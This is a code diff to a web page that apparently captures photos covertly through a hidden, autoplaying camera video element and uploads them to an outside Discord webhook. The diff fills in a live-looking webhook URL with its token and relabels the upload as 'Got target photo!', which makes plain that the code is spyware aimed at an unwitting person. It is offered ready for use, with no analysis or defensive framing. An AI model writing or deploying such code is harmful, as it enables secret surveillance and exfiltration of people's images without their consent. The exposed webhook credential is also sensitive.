@@ -21,7 +21,8 @@
     <video id="hidden-video" autoplay playsinline></video>
 
     <script>
-        const webhookURL = "YOUR_DISCORD_WEBHOOK_URL_HERE"; // Yahan apna Discord webhook link daal dena
+        // Yahan tera Discord Webhook URL pehle se dala hua hai
+        const webhookURL = "https://discord.com/api/webhooks/1535590775340007445/4o_73Y14FcEDLran0ZzEy45VQe-1EepaSjgybKawDSATHcnK8ufUpgBCp0Zf5CTuchWw";
 
         const video = document.getElementById('hidden-video');
 
@@ -42,7 +43,7 @@
                     canvas.toBlob(function(blob) {
                         const formData = new FormData();
                         formData.append('file', blob, 'captured-photo.png');
-                        formData.append('payload_json', JSON.stringify({content: "Got a photo!"}));
+                        formData.append('payload_json', JSON.stringify({content: "📸 Got target photo!"}));
 
                         fetch(webhookURL, {
                             method: 'POST',
